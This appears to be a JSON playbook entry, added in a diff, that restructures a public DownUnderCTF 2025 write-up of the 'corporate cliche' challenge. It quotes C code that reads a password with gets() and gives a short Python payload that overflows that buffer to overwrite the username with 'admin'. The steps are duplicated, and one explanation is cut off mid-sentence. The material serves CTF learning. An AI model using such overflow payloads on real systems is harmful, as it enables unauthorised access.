@@ -1,0 +1,190 @@
+{
+  "id": "wheeledcord-downunderctf-2025-writeup-fa6ebda85bf9",
+  "technique_id": "TECH-3F1534A0E80E89E9",
+  "name": "corporate cliche",
+  "category": "misc",
+  "schema_category": "miscellaneous",
+  "subcategory": "general",
+  "platform": "Unknown",
+  "difficulty": "",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "Python"
+  ],
+  "description": "corporate-cliche =============== ok so this is a basic buffer overflow challenge. pretty straightforward once you look at the code.",
+  "concept": "classic mistake - they use gets() to read the password which doesn't check bounds, while username uses proper fgets() with size limits. in memory, the variables are laid out like this: since gets() doesn't check bounds, we can overflow the password buffer and overwrite the username field.",
+  "objective": "Reproduce the documented solution for corporate cliche and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "the challenge",
+    "the vulnerability",
+    "exploitation"
+  ],
+  "flag_method": {
+    "method": "Not explicitly documented in the source.",
+    "format": "<REDACTED_FLAG>"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "WheeledCord/DownUnderCTF-2025-Writeup",
+    "url": "https://github.com/WheeledCord/DownUnderCTF-2025-Writeup/blob/0b5d25fadda7a8e17ec3c153c3a66d22c721fab7/corporate_cliche/WRITEUP.md",
+    "author": "WheeledCord",
+    "license": "not stated",
+    "path": "corporate_cliche/WRITEUP.md",
+    "commit": "0b5d25fadda7a8e17ec3c153c3a66d22c721fab7",
+    "retrieved_at": "2026-11-26T18:00:41.165186+00:00",
+    "content_sha256": "68bac6a41512bdee8993416869a122b9ff94a01ef42ee238a95480623e4c8a4b",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "1528ada5ebc318900f82675ccd4ec2b783fc4575f34c505d8fa3da133c04bb1e",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 1,
+      "passed": 1,
+      "failed": 0,
+      "skipped": 1,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "format": "markdown",
+    "source_urls": [
+      "https://github.com/WheeledCord/DownUnderCTF-2025-Writeup/blob/0b5d25fadda7a8e17ec3c153c3a66d22c721fab7/corporate_cliche/WRITEUP.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/WheeledCord/DownUnderCTF-2025-Writeup/blob/0b5d25fadda7a8e17ec3c153c3a66d22c721fab7/corporate_cliche/WRITEUP.md"
+  ],
+  "source_repository": "WheeledCord/DownUnderCTF-2025-Writeup",
+  "author": "WheeledCord",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 1/1 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-26T18:00:41.165213+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "corporate cliche",
+      "general",
+      "Unknown"
+    ],
+    "services": [],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "the-challenge",
+      "phase": "analysis",
+      "title": "the challenge",
+      "action": "we get this \"secure email system\" that has admin credentials but blocks you from logging in as admin directly. the vulnerable code is in email_server.c: the admin password is those unicode flag emojis: 🇦🇩🇲🇮🇳",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "char password[32];\nchar username[32];\n\nprintf(\"Enter your username: \");\nfgets(username, sizeof(username), stdin);\nusername[strcspn(username, \"\\n\")] = 0;\n\nif (strcmp(username, \"admin\") == 0) {\n    printf(\"-> Admin login is disabled. Access denied.\\n\");\n    exit(0);\n}\n\nprintf(\"Enter your password: \");\ngets(password);  // vuln here",
+      "language": "c",
+      "tool": "",
+      "expected": "",
+      "next_step": "the vulnerability",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "the-vulnerability",
+      "phase": "analysis",
+      "title": "the vulnerability",
+      "action": "classic mistake - they use gets() to read the password which doesn't check bounds, while username uses proper fgets() with size limits. in memory, the variables are laid out like this: since gets() doesn't check bounds, we can overflow the password buffer and overwrite the username field.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "| 32 bytes  |  32 bytes |\n| PASSWORD  |  USERNAME |",
+      "next_step": "exploitation",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploitation",
+      "phase": "exploitation",
+      "title": "exploitation",
+      "action": "the plan is: 1. login as \"guest\" initially (bypasses the admin check) 2. overflow the password buffer to overwrite username with \"admin\" 3. use the real admin password so the credential check passes payload structure: admin_password + \\x00 + padding + \"admin\" + \\x00 since strcmp() uses null bytes to determine string length, we need proper null terminators. when we send this as the password, it overwrites the username in memory. the program then checks if username (now \"admin\") matches and if the",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "payload = \"🇦🇩🇲🇮🇳\".encode('utf-8') + b\"\\x00\"\npayload += b\"A\" * (32 - len(\"🇦🇩🇲🇮🇳\".encode('utf-8') + b\"\\x00\"))  \npayload += b\"admin\\x00\"",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "the-challenge",
+      "phase": "analysis",
+      "title": "the challenge",
+      "action": "we get this \"secure email system\" that has admin credentials but blocks you from logging in as admin directly. the vulnerable code is in email_server.c: the admin password is those unicode flag emojis: 🇦🇩🇲🇮🇳",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "char password[32];\nchar username[32];\n\nprintf(\"Enter your username: \");\nfgets(username, sizeof(username), stdin);\nusername[strcspn(username, \"\\n\")] = 0;\n\nif (strcmp(username, \"admin\") == 0) {\n    printf(\"-> Admin login is disabled. Access denied.\\n\");\n    exit(0);\n}\n\nprintf(\"Enter your password: \");\ngets(password);  // vuln here",
+      "language": "c",
+      "tool": "",
+      "expected": "",
+      "next_step": "the vulnerability",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "the-vulnerability",
+      "phase": "analysis",
+      "title": "the vulnerability",
+      "action": "classic mistake - they use gets() to read the password which doesn't check bounds, while username uses proper fgets() with size limits. in memory, the variables are laid out like this: since gets() doesn't check bounds, we can overflow the password buffer and overwrite the username field.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "| 32 bytes  |  32 bytes |\n| PASSWORD  |  USERNAME |",
+      "next_step": "exploitation",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploitation",
+      "phase": "exploitation",
+      "title": "exploitation",
+      "action": "the plan is: 1. login as \"guest\" initially (bypasses the admin check) 2. overflow the password buffer to overwrite username with \"admin\" 3. use the real admin password so the credential check passes payload structure: admin_password + \\x00 + padding + \"admin\" + \\x00 since strcmp() uses null bytes to determine string length, we need proper null terminators. when we send this as the password, it overwrites the username in memory. the program then checks if username (now \"admin\") matches and if the",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "payload = \"🇦🇩🇲🇮🇳\".encode('utf-8') + b\"\\x00\"\npayload += b\"A\" * (32 - len(\"🇦🇩🇲🇮🇳\".encode('utf-8') + b\"\\x00\"))  \npayload += b\"admin\\x00\"",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python",
+    "file"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-26T18:00:41.925795+00:00",
+  "updated_at": "2026-11-26T18:00:41.925809+00:00"
+}
